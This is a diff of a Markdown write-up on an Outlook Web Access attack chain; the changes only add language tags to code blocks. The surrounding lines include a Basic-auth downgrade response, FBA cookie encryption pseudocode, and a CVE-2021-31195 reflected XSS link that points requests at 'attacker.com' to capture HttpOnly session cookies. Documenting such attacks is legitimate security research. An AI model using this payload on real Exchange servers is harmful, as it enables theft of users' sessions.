@@ -64,7 +64,7 @@ certbot certonly --standalone -d autodiscover.example.tld
 
 **Step 3: Auth Downgrade Response**
 
-```
+```http
 HTTP/1.1 401 Unauthorized
 WWW-Authenticate: Basic realm="autodiscover"
 ```
@@ -118,7 +118,7 @@ all headers including HttpOnly cookies captured. One-click.
 
 ### FBA Cookie Encryption Structure
 
-```
+```text
 @key      = GetServerSSLCert().GetPrivateKey()
 cadataSig = RSA(@key).Encrypt("Fba Rocks!")
 cadataIV  = RSA(@key).Encrypt(GetRandomBytes(16))
@@ -156,7 +156,7 @@ irrecoverable.
 
 ### CVE-2021-31195: Reflected XSS in frowny.aspx
 
-```
+```text
 https://exchange.target.example.com/owa/auth/frowny.aspx
   ?app=people&et=ServerError&esrc=MasterPage
   &te=\
@@ -182,13 +182,13 @@ Padding oracle runs offline. Victim's browser no longer required.
 
 **Step 1: Send malicious link**
 
-```
+```text
 https://exchange.target.example.com/owa/auth/frowny.aspx?app=people&et=ServerError&esrc=MasterPage&te=\&refurl=}}};document.cookie='X-AnonResource-Backend=attacker.com';//
 ```
 
 **Step 2: Capture HttpOnly cookies on attacker server**
 
-```
+```text
 Cookie: cadata=<encrypted_blob>; cadataKey=<rsa_encrypted>; cadataIV=<rsa_encrypted>; cadataTTL=<encrypted>; cadataSig=<encrypted>
 ```
 
